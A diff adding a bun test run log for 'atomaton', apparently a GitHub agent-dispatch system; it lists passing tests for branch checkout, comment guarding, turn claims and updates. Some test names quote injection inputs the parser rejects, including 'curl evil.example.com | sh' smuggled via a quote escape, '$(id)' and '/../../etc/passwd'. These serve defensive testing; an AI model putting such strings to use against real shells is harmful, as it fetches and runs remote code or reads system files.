@@ -1,0 +1,1377 @@
+bun test v1.4.2 (744846f84)
+
+src/entrypoints/machinery/resolve-pr-branch.test.ts:
+To /tmp/atomaton-pr-branch-vcsiO4/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-pr-branch-vcsiO4/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-pr-branch-vcsiO4/work'...
+done.
+(pass) resolve-pr-branch.ts > names the pull request's head branch when this repository has it [76.06ms]
+To /tmp/atomaton-pr-branch-o7wqEK/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-pr-branch-o7wqEK/work'...
+done.
+(pass) resolve-pr-branch.ts > a head branch of HEAD is refused rather than passed on [53.37ms]
+To /tmp/atomaton-pr-branch-BsLUeU/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-pr-branch-BsLUeU/work'...
+done.
+(pass) resolve-pr-branch.ts > a fork's head branch is refused, even when a branch of that name exists here [51.22ms]
+To /tmp/atomaton-pr-branch-k4bpnc/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-pr-branch-k4bpnc/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-pr-branch-k4bpnc/work'...
+done.
+(pass) resolve-pr-branch.ts > a head branch this repository does not have is refused [70.11ms]
+(pass) resolve-pr-branch.ts > an unreadable origin is not reported as a branch this repository lacks [29.58ms]
+(pass) resolve-pr-branch.ts > a failed read is no branch, not a failed run [19.94ms]
+(pass) resolve-pr-branch.ts > output that is not the JSON asked for is no branch either [18.77ms]
+(pass) resolve-pr-branch.ts > missing arguments resolve to no branch and still exit 0 [11.83ms]
+
+src/entrypoints/machinery/config-failure-modes.test.ts:
+(pass) merge-tool-packages.ts > a missing config installs the shipped packages and says nothing [12.89ms]
+(pass) merge-tool-packages.ts > a broken config fails the step, naming the file and the parse error [14.93ms]
+(pass) read-secret-names.ts > a config that is not there declares nothing and does not fail [12.04ms]
+(pass) read-secret-names.ts > a broken config fails the step instead of declaring nothing [12.28ms]
+(pass) write-tools-file.ts > a missing config fails with its own sentence [11.69ms]
+(pass) write-tools-file.ts > a broken config fails with a different sentence [15.49ms]
+(pass) write-tools-file.ts > a config that parses to nothing writes the shipped tools and exits 0 [17.51ms]
+(pass) write-metrics-report.ts > a missing config does not fail the report [17.82ms]
+(pass) write-metrics-report.ts > a broken config fails the step [15.90ms]
+(pass) validate-deliverable.ts > a tree with no release manifest cannot be checked [17.41ms]
+(pass) validate-deliverable.ts > reports a tree with no config.yaml as missing it [18.50ms]
+(pass) validate-deliverable.ts > reports a broken config.yaml as invalid YAML [22.20ms]
+(pass) validate-deliverable.ts > a check that could not be performed writes down why, and still writes the report [19.72ms]
+(pass) validate-deliverable.ts > a check that ran leaves the reason empty [23.06ms]
+(pass) validate-deliverable.ts > reports a tree whose agent definitions are not a directory as one it cannot check [18.22ms]
+
+src/entrypoints/machinery/dispatch-post-merge.test.ts:
+(pass) dispatch-post-merge.ts > re-invokes the origin agent when the parent is open [80.06ms]
+(pass) dispatch-post-merge.ts > does not decide on the payload's copy of the body [31.40ms]
+(pass) dispatch-post-merge.ts > re-invokes the agent a tag on the thread names, when the body names none [77.07ms]
+(pass) dispatch-post-merge.ts > a person's comment does not decide the handoff [28.67ms]
+(pass) dispatch-post-merge.ts > does not re-invoke anyone when the pull request has no parent [27.82ms]
+(pass) dispatch-post-merge.ts > does not re-invoke anyone when the parent is already closed [33.84ms]
+(pass) dispatch-post-merge.ts > stands down so the aggregate job runs when no origin agent is tagged [33.64ms]
+
+src/entrypoints/machinery/checkout-branch.test.ts:
+To /tmp/atomaton-checkout-0CNLUo/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-0CNLUo/remote.git
+   fe9884e..5e6dbf7  main -> main
+Cloning into '/tmp/atomaton-checkout-0CNLUo/work'...
+done.
+HEAD is now at fe9884e the commit a job-start snapshot would hold
+(pass) the branch a `pr` run pushes to > re-labels the tip this step fetched, not the commit the job started on (#301) [71.26ms]
+To /tmp/atomaton-checkout-CSmzpo/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-CSmzpo/remote.git
+   701ac1d..e082d9d  main -> main
+Cloning into '/tmp/atomaton-checkout-CSmzpo/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch a `pr` run pushes to > with no branch resolved it stays detached and says so [59.91ms]
+To /tmp/atomaton-checkout-FDrbJ0/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-FDrbJ0/remote.git
+   701ac1d..e082d9d  main -> main
+Cloning into '/tmp/atomaton-checkout-FDrbJ0/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch a `pr` run pushes to > a branch this repository does not have leaves the run detached rather than dead [65.70ms]
+To /tmp/atomaton-checkout-Z9dn8D/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-Z9dn8D/remote.git
+   701ac1d..e082d9d  main -> main
+To /tmp/atomaton-checkout-Z9dn8D/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-checkout-Z9dn8D/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a resumed branch is checked out and published [78.13ms]
+To /tmp/atomaton-checkout-9jKApH/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-9jKApH/remote.git
+   701ac1d..e082d9d  main -> main
+Cloning into '/tmp/atomaton-checkout-9jKApH/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > the base branch is checked out without being published as BRANCH [66.83ms]
+To /tmp/atomaton-checkout-o8qqT9/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-o8qqT9/remote.git
+   701ac1d..e082d9d  main -> main
+To /tmp/atomaton-checkout-o8qqT9/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-checkout-o8qqT9/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a resume wins over the base, so a run never re-starts on the base [80.24ms]
+To /tmp/atomaton-checkout-cqQ2ya/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-cqQ2ya/remote.git
+   701ac1d..e082d9d  main -> main
+Cloning into '/tmp/atomaton-checkout-cqQ2ya/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > with neither, the run stays where it is and nothing is published [59.36ms]
+To /tmp/atomaton-checkout-MZqygX/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-MZqygX/remote.git
+   701ac1d..e082d9d  main -> main
+Cloning into '/tmp/atomaton-checkout-MZqygX/work'...
+done.
+HEAD is now at 701ac1d the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a resolved branch that origin does not have fails the step [59.18ms]
+
+src/entrypoints/machinery/resume-subtree.test.ts:
+(pass) resume-subtree.ts > a node whose thread could not be read is warned about, not called unstopped [67.40ms]
+(pass) resume-subtree.ts > a node whose last run ended otherwise is not resumed, and nothing is warned about [66.98ms]
+
+src/entrypoints/machinery/prune-atomaton-data.test.ts:
+(pass) prune-atomaton-data.ts > asks the issues API the way gh expects to be asked [48.07ms]
+(pass) prune-atomaton-data.ts > reads both open and closed, since one call returns neither [47.84ms]
+(pass) prune-atomaton-data.ts > takes the closed issue, leaves the open one and the one still running [46.90ms]
+(pass) prune-atomaton-data.ts > never takes a session, whatever its issue says [46.38ms]
+(pass) prune-atomaton-data.ts > never reaches the search index [45.98ms]
+(pass) prune-atomaton-data.ts > --dry-run pushes nothing [48.73ms]
+
+src/entrypoints/machinery/resolve-entry-agent.test.ts:
+(pass) resolve-entry-agent.ts > emits agent/number/type/notify when body starts with a slash command [15.05ms]
+(pass) resolve-entry-agent.ts > looks past an invisible tag above the command [14.93ms]
+(pass) resolve-entry-agent.ts > dispatches a bare command that closes the body [14.93ms]
+(pass) resolve-entry-agent.ts > dispatches the command below prose, past a path line that is not a command [15.15ms]
+(pass) resolve-entry-agent.ts > writes nothing when a sentence merely mentions an agent [14.96ms]
+(pass) resolve-entry-agent.ts > writes nothing when a later line only looks like a command [15.06ms]
+(pass) resolve-entry-agent.ts > a warned opening line does not veto a real command below it [14.86ms]
+(pass) resolve-entry-agent.ts > writes nothing when body has no slash command [14.94ms]
+(pass) resolve-entry-agent.ts > emits nothing when the only command is inside a fence [14.90ms]
+(pass) resolve-entry-agent.ts > reads the first command in prose, past a fenced sample [15.03ms]
+(pass) resolve-entry-agent.ts > dispatches what the thread holds now, not the payload's snapshot of it [14.89ms]
+(pass) resolve-entry-agent.ts > stops the step, writing nothing, when the issue cannot be read [14.99ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/engineer"; curl evil.example.com | sh; #' (a quote escaping the shell string) [14.77ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/engineer$(id)' (a command substitution) [14.87ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/engineer implement the thing' (instructions on the command line) [15.02ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/Engineer' (an uppercase name) [15.60ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/../../etc/passwd' (a path traversal) [15.10ms]
+
+src/entrypoints/machinery/manage-dispatch-loop.test.ts:
+(pass) manage-dispatch-loop.ts reads shaped bodies > the machinery's own no-change result is counted [21.10ms]
+(pass) manage-dispatch-loop.ts reads shaped bodies > the same text in a person's comment is not [21.35ms]
+
+src/entrypoints/machinery/ask-again.test.ts:
+(pass) ask-again.ts > the second turn's report becomes the run's, on its exit code [29.32ms]
+(pass) ask-again.ts > a loop abort's exit is replaced by the turn whose report is published [29.17ms]
+(pass) ask-again.ts > a second closing message that breaks the rule has its calls refused [29.15ms]
+(pass) ask-again.ts > a second closing message no reader could start has its calls refused [29.16ms]
+(pass) ask-again.ts > a person's stop during the second turn keeps the report and adds what the turn wrote [20.93ms]
+(pass) ask-again.ts > a person's stop during a second turn that wrote nothing leaves the report as it was [20.52ms]
+(pass) ask-again.ts > a second attempt that failed leaves the first ending standing, and restores the session [19.61ms]
+(pass) ask-again.ts > a machinery failure of the script's own is loud, not a quiet second turn [19.09ms]
+(pass) ask-again.ts > no agent name is refused before anything is launched [10.58ms]
+(pass) ask-again.ts > a caller that leaves an argument out is refused, not defaulted [10.39ms]
+
+src/entrypoints/machinery/guard-comment-during-run.test.ts:
+(pass) guard-comment-during-run.ts > deletes the comment and notifies the commenter when the ball is with an agent [110.95ms]
+(pass) guard-comment-during-run.ts > leaves the comment alone when the ball is with a person [27.87ms]
+(pass) guard-comment-during-run.ts > does not delete a person's own command — it is the request that starts the turn [59.62ms]
+(pass) guard-comment-during-run.ts > keeps a comment that arrived on a person's turn, even when a command follows it [59.49ms]
+(pass) guard-comment-during-run.ts > deletes a comment that arrives while the ball is with an agent [108.44ms]
+(pass) guard-comment-during-run.ts > deletes a comment carrying more than one command, and says which [45.05ms]
+(pass) guard-comment-during-run.ts > a quoted command is not a second command [28.69ms]
+(pass) guard-comment-during-run.ts > a fenced command is not a second command [27.82ms]
+(pass) guard-comment-during-run.ts > a comment on a parked node is removed, and the notice names the resume moment [122.26ms]
+(pass) guard-comment-during-run.ts > does not refuse two commands when the parse step never ran [29.92ms]
+(pass) guard-comment-during-run.ts > does not refuse two commands on a closed node [27.33ms]
+(pass) guard-comment-during-run.ts > says the ball is with an agent too when both rules hold [108.13ms]
+(pass) guard-comment-during-run.ts > a pull request body naming a reviewer does not block a comment [26.64ms]
+(pass) guard-comment-during-run.ts > the notice says the ball is with an agent, not that a label is active [109.56ms]
+(pass) guard-comment-during-run.ts > deletes a person's comment while the machinery holds a validation (#965) [107.20ms]
+(pass) guard-comment-during-run.ts > deletes a person's comment after an unclaimed command (#965) [114.80ms]
+(pass) guard-comment-during-run.ts > keeps a person's comment once the agent has handed the turn back [33.14ms]
+(pass) guard-comment-during-run.ts > deletes a person's comment under an awaiting-checks ending with no claim (#965) [127.09ms]
+(pass) guard-comment-during-run.ts > keeps deleting on an awaiting-checks hold inside its own grace [135.11ms]
+(pass) guard-comment-during-run.ts > keeps the comment the expiry invited once its ending has answered the parked claim (#1265) [66.60ms]
+(pass) guard-comment-during-run.ts > takes down the same comment under an expiry ending that answered nothing (#1265) [118.88ms]
+(pass) guard-comment-during-run.ts > fails closed when the thread cannot be read [29.94ms]
+(pass) guard-comment-during-run.ts > reads the comment's body back before deleting it [117.95ms]
+(pass) guard-comment-during-run.ts > the preserved body is fenced one longer than any fence inside it [117.47ms]
+(pass) guard-comment-during-run.ts > says the text could not be preserved when the read-back fails [119.39ms]
+(pass) guard-comment-during-run.ts > does not quote the body when the deletion failed [119.54ms]
+(pass) guard-comment-during-run.ts > keeps the comment when the run that claimed the turn has finished [65.02ms]
+(pass) guard-comment-during-run.ts > asks the thread once, and the run question through the canonical fact (#1146) [119.56ms]
+(pass) guard-comment-during-run.ts > still deletes while the run that claimed the turn is going [118.71ms]
+(pass) guard-comment-during-run.ts > keeps deleting when the run's status cannot be read [119.64ms]
+(pass) guard-comment-during-run.ts > keeps a person's comment on a park past its grace with nothing open under it [72.36ms]
+(pass) guard-comment-during-run.ts > keeps deleting on a park whose grace has not passed [135.27ms]
+(pass) guard-comment-during-run.ts > keeps deleting on a park with work still open under it [135.51ms]
+(pass) guard-comment-during-run.ts > keeps a person's comment when the hand-off's request has no run coming (#986) [67.13ms]
+(pass) guard-comment-during-run.ts > keeps deleting while a run for the node is queued (#986) [116.74ms]
+(pass) guard-comment-during-run.ts > keeps deleting when the node's run listing cannot be read (#986) [72.26ms]
+(pass) guard-comment-during-run.ts > truncates a body over the ceiling, and says so [108.79ms]
+(pass) guard-comment-during-run.ts > a notice that could not be posted fails the step [112.28ms]
+(pass) guard-comment-during-run.ts > the turn is read again immediately before the notice (#1050) > says the turn came back when the run handed it back during the delete [78.32ms]
+(pass) guard-comment-during-run.ts > the turn is read again immediately before the notice (#1050) > places the second read after the DELETE and before the notice [110.46ms]
+(pass) guard-comment-during-run.ts > the turn is read again immediately before the notice (#1050) > says the turn could not be read again rather than picking a side [78.95ms]
+
+src/entrypoints/machinery/fetch-events.test.ts:
+(pass) fetch-events.ts > fetches issue events (body + comments) sorted by created_at [42.91ms]
+(pass) fetch-events.ts > a diff arrives byte for byte, tags and all [47.60ms]
+(pass) fetch-events.ts > a sub-issue's body event names its parent [39.83ms]
+(pass) fetch-events.ts > a root issue carries no parent line [40.01ms]
+(pass) fetch-events.ts > a parent that could not be read adds no line and does not fail the run [39.07ms]
+(pass) fetch-events.ts > a degraded context endpoint costs context, not the run [45.49ms]
+(pass) fetch-events.ts > a thread that could not be read is not a thread without comments [39.11ms]
+(pass) fetch-events.ts > a missing pull request still fails, and names the call [20.04ms]
+(pass) fetch-events.ts > keeps Issue-local context when linked PR search fails [39.20ms]
+(pass) fetch-events.ts > a candidate that only mentions the issue number is not a linked PR [71.17ms]
+(pass) fetch-events.ts > a candidate that quotes the tag inside a fence is not a linked PR [40.49ms]
+(pass) fetch-events.ts > Issue and linked PR runs produce the same serial context and canonical key [203.20ms]
+
+src/entrypoints/machinery/restore-agent-session.test.ts:
+(pass) restore-agent-session.ts > uses context directories and allocates per-agent archive sequence numbers [0.19ms]
+(pass) restore-agent-session.ts > restores only the canonical context-scoped session [0.08ms]
+(pass) restore-agent-session.ts > keeps a store that could not be read apart from a store with no session in it [0.05ms]
+(pass) restore-agent-session.ts > a failed read stops the step and leaves the session it could not read alone [10.19ms]
+(pass) restore-agent-session.ts > a repository with no session branch yet starts fresh rather than failing [9.62ms]
+(pass) restore-agent-session.ts > a stored session is written out and read back [11.21ms]
+(pass) restore-agent-session.ts > recovery refuses to archive over a read it could not make [10.69ms]
+
+src/entrypoints/machinery/check-ending.test.ts:
+(pass) check-ending.ts > an agent and a person is the message the rule exists for [10.79ms]
+(pass) check-ending.ts > one agent is a call and is allowed [10.53ms]
+(pass) check-ending.ts > one person is a call and is allowed [10.35ms]
+(pass) check-ending.ts > two people are two calls [10.76ms]
+(pass) check-ending.ts > nobody is allowed [10.25ms]
+(pass) check-ending.ts > a directive naming no definition is a line no reader would start [10.76ms]
+(pass) check-ending.ts > and on its own it is the whole problem [10.49ms]
+(pass) check-ending.ts > a stranger is not a call [10.03ms]
+(pass) check-ending.ts > a missing list makes a mention nobody's call [10.35ms]
+
+src/entrypoints/machinery/notify-limit-reached.test.ts:
+(pass) notify-limit-reached.ts > mentions the notify login when given [30.21ms]
+(pass) notify-limit-reached.ts > omits the mention when notify is not given [33.21ms]
+(pass) notify-limit-reached.ts > names the repetition loop rather than saying it ran out of time [33.41ms]
+(pass) notify-limit-reached.ts > carries the sentence a person acts on, and no tally [36.97ms]
+(pass) notify-limit-reached.ts > still says ran out of time for the clock [38.37ms]
+(pass) notify-limit-reached.ts > says the run ran out of context when it did, not that it ran out of time [33.43ms]
+(pass) notify-limit-reached.ts > turns red when the notice cannot be posted [27.50ms]
+(pass) notify-limit-reached.ts > turns red when the notice does not read back as written [3559.85ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > posts the notice behind the claim when nothing newer stands on the thread [49.91ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > the ending the result step wrote anchors the notice when it is the newest word [46.68ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a newer command after the ending stands the notice down [38.48ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > an ending named but absent from the listing still stands [57.55ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a newer claim stands the notice down, and nothing posts [36.99ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a takeover on the ask's marker stands the notice down [35.34ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a newer dispatch on the thread stands the notice down [36.66ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a node that closed stands the notice down [35.21ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a thread nobody could read stands the notice down, and the step exits clean [34.28ms]
+(pass) notify-limit-reached.ts > the judgment before the notice (#998) > a run that claimed no ask posts the notice without reading the thread [32.62ms]
+
+src/entrypoints/machinery/write-issue-tree-dashboard.test.ts:
+(pass) checksOf > no commit reported yet is pending, not success [0.16ms]
+(pass) checksOf > a failed check run or commit status is failing [0.05ms]
+(pass) checksOf > success, with skipped suites still success [0.02ms]
+(pass) checksOf > a failure anywhere among the suites is failing [0.02ms]
+(pass) issuesForPr > the atomaton branch names the issue it delivers [0.14ms]
+(pass) issuesForPr > closing keywords in the body link the issues too [0.03ms]
+(pass) issuesForPr > a bare #mention without a keyword links nothing [0.01ms]
+(pass) repoCoordinates > OWNER/REPO splits; anything else refuses [0.07ms]
+(pass) agentOf > the newest footer names the agent [0.07ms]
+(pass) agentOf > a claim posted after the run does not hide it [0.02ms]
+(pass) agentOf > a thread with no run in it names nobody [0.02ms]
+(pass) agentOf > only a well-formed agent name is read out of a footer
+(pass) commentersOf > most recent first, and the opener is not a commenter of their own thread [0.08ms]
+(pass) commentersOf > two is what the row has room for, and each person once [0.03ms]
+(pass) commentersOf > a comment whose author is gone is skipped, avatar and all [0.03ms]
+(pass) issueDataOf and prDataOf > an issue carries its author, its commenters and the agent that last ran [0.12ms]
+(pass) issueDataOf and prDataOf > a pull request carries its title, labels, checks and agent [0.07ms]
+(pass) issueDataOf and prDataOf > a deleted account's author is nobody, not an empty login [0.01ms]
+(pass) collectIssues > a pull request lands on the issue its branch names, with its own row's facts [0.30ms]
+(pass) collectIssues > a pull request naming an issue the walk did not fetch is not on the page [0.04ms]
+(pass) collectIssues > an issue's own state comes through as the page's machine state [0.02ms]
+(pass) the page a close writes > with no --run-number the page is written and names no run [26.42ms]
+(pass) the page a close writes > the closed node reads done even while its label still says needs you [26.36ms]
+(pass) the page a close writes > --run-number is still what a run's own step puts on the page [26.18ms]
+
+src/entrypoints/machinery/stop-on-pr-close.test.ts:
+(pass) stop-on-pr-close.ts > a run holding the pull request > is asked to stop through the tag the running job polls for [30.44ms]
+(pass) stop-on-pr-close.ts > a run holding the pull request > is kept out of the next session's context [28.62ms]
+(pass) stop-on-pr-close.ts > a run holding the pull request > a merge says the work is already in, and offers no resume [27.19ms]
+(pass) stop-on-pr-close.ts > a run holding the pull request > a close that merged nothing does not claim the work landed [27.04ms]
+(pass) stop-on-pr-close.ts > a pull request nobody is holding > the run already reported: nothing to stop [22.13ms]
+(pass) stop-on-pr-close.ts > a pull request nobody is holding > an empty thread: nothing to stop, and nothing else read [20.70ms]
+(pass) stop-on-pr-close.ts > a stop already on the thread > newer than the claim is not repeated [21.35ms]
+(pass) stop-on-pr-close.ts > a stop already on the thread > older than the claim does not suppress anything [26.94ms]
+(pass) stop-on-pr-close.ts > a stop already on the thread > inside a quotation is not a request [27.58ms]
+(pass) stop-on-pr-close.ts > a thread that cannot be read fails rather than staying quiet [19.92ms]
+(pass) stop-on-pr-close.ts > a stop that did not land fails, because the comment IS the stop [34.14ms]
+(pass) stop-on-pr-close.ts > a failed post gets one retry, only behind a re-read > a transient-shaped failure posts once more, and only once more [41.08ms]
+(pass) stop-on-pr-close.ts > a failed post gets one retry, only behind a re-read > a stop the re-read finds means no retry at all [34.85ms]
+(pass) stop-on-pr-close.ts > the person who merged or closed it > the person the run will report to is sent the stop request without the receipt [39.03ms]
+(pass) stop-on-pr-close.ts > the person who merged or closed it > anybody else still gets the notice [38.55ms]
+(pass) stop-on-pr-close.ts > a missing --number is a usage error, not a silent success [13.61ms]
+
+src/entrypoints/machinery/resolve-notify.test.ts:
+(pass) resolve-notify.ts > a human author is the answer [21.35ms]
+(pass) resolve-notify.ts > a notify tag beats the author [21.38ms]
+(pass) resolve-notify.ts > nothing to go on falls back to the repository owner [20.85ms]
+(pass) resolve-notify.ts > an unreadable issue falls back to the owner rather than to silence [21.14ms]
+
+src/entrypoints/machinery/record-run-metadata.test.ts:
+(pass) record-run-metadata.ts > preserves the GitHub reconciliation version while updating run metadata [0.11ms]
+
+src/entrypoints/machinery/claim-turn.test.ts:
+(pass) raceOutcome > a claim with nothing older on the same ask holds the turn [0.08ms]
+(pass) raceOutcome > an older claim on the same ask wins, and this run backs off [0.11ms]
+(pass) raceOutcome > a claim on a DIFFERENT ask does not back this one off [0.04ms]
+(pass) raceOutcome > a claim newer than mine is not consulted — only the older one holds [0.01ms]
+(pass) raceOutcome > the fix cycle: the re-validated run claims the fresh push comment, not the pushing run's ask [0.03ms]
+(pass) raceOutcome > two runs for one push comment race on it the way they race on a command [0.02ms]
+(pass) raceOutcome > only took tags count: a remark that mentions an ask is not a claim [0.02ms]
+(pass) raceOutcome > a took tag quoted in a fenced sample does not back this run off [0.04ms]
+(pass) raceOutcome > an older claim whose run has finished does not back this run off [0.06ms]
+(pass) raceOutcome > an older claim whose run may still be working backs this run off [0.02ms]
+(pass) raceOutcome > a claim that names no run, or a run nobody could ask about, still blocks [0.08ms]
+(pass) raceOutcome > without the lookup the comparison is the strict older-id one [0.02ms]
+(pass) raceOutcome > an older claim whose finished run ANSWERED the ask backs this run off [0.06ms]
+(pass) raceOutcome > an ending for another ask, or from another run, leaves the dead claim dead [0.14ms]
+(pass) raceOutcome > an ending quoted in a fenced sample has answered nothing [0.12ms]
+(pass) claimCommentBody > the claim is machinery bookkeeping: excluded from the model's context [0.02ms]
+(pass) claimCommentBody > the claim also carries a line a person can read, under the tags (#349) [0.02ms]
+(pass) claimCommentBody > the visible line is prose only: it claims the turn and moves nothing else [0.09ms]
+(pass) claimOnMarkerBody > appends the claim under the marker instead of writing a second comment [0.04ms]
+(pass) claimOnMarkerBody > the marker's llm-context stays exactly as its writer set it [0.05ms]
+(pass) claimOnMarkerBody > a claim on one marker does not read as a claim on another ask [0.02ms]
+(pass) claim-turn.ts on a dispatch marker > appends the claim to the marker and posts no second comment [38.85ms]
+(pass) claim-turn.ts on a dispatch marker > backs off without touching a marker another run already claimed [26.80ms]
+(pass) claim-turn.ts on a dispatch marker > leaves an earlier attempt's claim in place when the same run is re-run [27.39ms]
+(pass) claim-turn.ts on a dispatch marker > does not take over a marker whose finished holder answered the ask [22.98ms]
+(pass) claim-turn.ts on a dispatch marker > a re-run whose earlier attempt answered the ask backs off instead of repeating it [23.54ms]
+(pass) claim-turn.ts on a dispatch marker > takes the line over when the holder finished without answering [52.50ms]
+(pass) claim-turn.ts on a dispatch marker > backs off when another run's claim overwrote this one between the edit and the read [37.40ms]
+(pass) claim-turn.ts on a dispatch marker > a person's comment is never edited: the claim is still posted as its own comment [41.63ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > mints a dispatch marker and claims it in place; the ask output names the minted id [1062.93ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > a pull request run mints a marker that says pull request [40.35ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > refuses to mint without an agent: an ask no reader could route is not minted [13.73ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > a marker that never becomes visible fails the step rather than claiming blind [7053.69ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > an older command this claim proves nobody will take up is left, with a notice [68.58ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > a command asking for the agent this run is stays — this run is its execution [45.29ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > the ask being claimed is never removed, whoever wrote it [44.07ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > an older command another run already took up stays — it is the record of that run [61.13ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > an older remark with no command in it is left alone [40.32ms]
+
+src/entrypoints/machinery/update-atomaton.test.ts:
+(pass) a run that cannot start > no token is a red run that touches nothing [40.13ms]
+(pass) a run that cannot start > a dirty working tree is refused before anything is written [49.39ms]
+(pass) a run that cannot start > a checkout with no manifest is refused, rather than reading as up to date [23.36ms]
+(pass) a run that cannot start > an unreadable target release is a red run, not an empty one [59.85ms]
+(pass) a run that is already settled > the tree is on the release asked for: nothing is done, nothing is called [45.54ms]
+(pass) a clean update > applies the plan, pushes the branch, opens the pull request, merges after the checks [198.59ms]
+(pass) a clean update > a fork's pull request on the same branch is neither rewritten nor merged [193.60ms]
+(pass) a clean update > a pull request the other run opened while this one pushed is edited, not duplicated [194.75ms]
+(pass) a clean update > the pull request this repository already has is edited, not opened again [199.51ms]
+(pass) a version whose pull request a person closed > nothing is applied, pushed, opened or started [84.24ms]
+(pass) a version whose pull request a person closed > the reason and the next step are said once on the thread that asked [145.47ms]
+(pass) a version whose pull request a person closed > a person quoting the marker does not stand in for the notice [84.21ms]
+(pass) a version whose pull request a person closed > a thread carrying only the old wire form is told once more [84.48ms]
+(pass) a version whose pull request a person closed > with no thread asking, it is said on the open notice [90.16ms]
+(pass) a version whose pull request a person closed > with neither a thread nor a notice, it is said on the pull request that was closed [86.58ms]
+(pass) a version whose pull request a person closed > a merged pull request is not a decline [191.47ms]
+(pass) a version whose pull request a person closed > reopening the pull request resumes the update on it [192.26ms]
+(pass) a clean update continued > the release that adds the entry workflow dispatches validation itself [203.57ms]
+(pass) a clean update continued > a notice standing open is closed, with the pull request named [206.68ms]
+(pass) a clean update continued > the pull request body reports the plan, and the leftovers it did not touch [201.35ms]
+(pass) an update that replaces content this repository wrote > the overwrite applies, the pull request names the path, and nothing merges yet [139.24ms]
+(pass) an update that replaces content this repository wrote > a path this tree deleted is replaced too, and named [136.56ms]
+(pass) an update that replaces content this repository wrote > the thread that asked is told the merge waits for the restoring commits [144.90ms]
+(pass) an update that replaces content this repository wrote > the notice is told once, however often the update is re-dispatched [265.43ms]
+(pass) the overwrite commit > names both releases, as trailers git can read [211.57ms]
+(pass) an update that is nothing but a name > a target whose contents match the tree's release changes nothing and opens nothing [69.40ms]
+(pass) the branch the push lands on > a second run for the same release stands down instead of replacing the first commit [424.53ms]
+(pass) the branch the push lands on > a branch carrying a commit this run did not make is left alone [123.87ms]
+(pass) the branch the push lands on > the thread that asked is told the reason and the next step [128.75ms]
+(pass) the branch the push lands on > with nobody asking, the open notice is told instead [136.77ms]
+(pass) the branch the push lands on > a stood-down branch whose pull request stands is not reset by deleting it [228.03ms]
+(pass) the branch the push lands on > with neither, nothing is posted and the log is the whole of it [125.61ms]
+(pass) the branch the push lands on > the same stand-down is not posted a second time onto the thread that asked [128.72ms]
+(pass) the branch the push lands on > the same stand-down is not posted a second time onto the notice either [150.86ms]
+(pass) the branch the push lands on > a stand-down whose words are not on the thread yet is still posted [141.69ms]
+(pass) the branch the push lands on > a thread that cannot be read is answered, rather than the report being dropped [135.22ms]
+(pass) the branch the push lands on > a branch the origin does not hold yet is pushed, as it always was [200.56ms]
+(pass) the branch the push lands on > an origin that cannot be read is a red run, not a push over what it holds [87.33ms]
+(pass) the push argv > a GitHub https remote is pushed with the update token, the checkout's header reset [0.11ms]
+(pass) the push argv > a `.git` suffix is not carried into the URL the token is put in [0.03ms]
+(pass) the push argv > a remote that is not GitHub https keeps the checkout's own credentials [0.06ms]
+(pass) the definitions a release brings > are left as the project has them, and shown as a diff in the pull request body [202.52ms]
+(pass) the definitions a release brings > a release that does not change them says so under the same heading [206.48ms]
+
+src/entrypoints/machinery/report-config-findings.test.ts:
+(pass) report-config-findings starting the agent > dispatches the agent the config named, on the issue it opened [75.98ms]
+(pass) report-config-findings starting the agent > a config naming no agent stops the run and names the key [21.05ms]
+(pass) report-config-findings starting the agent > a dispatch that does not go out warns, and the job still passes [40.66ms]
+(pass) report-config-findings starting the agent > an open issue already reporting this finding is left alone [26.15ms]
+
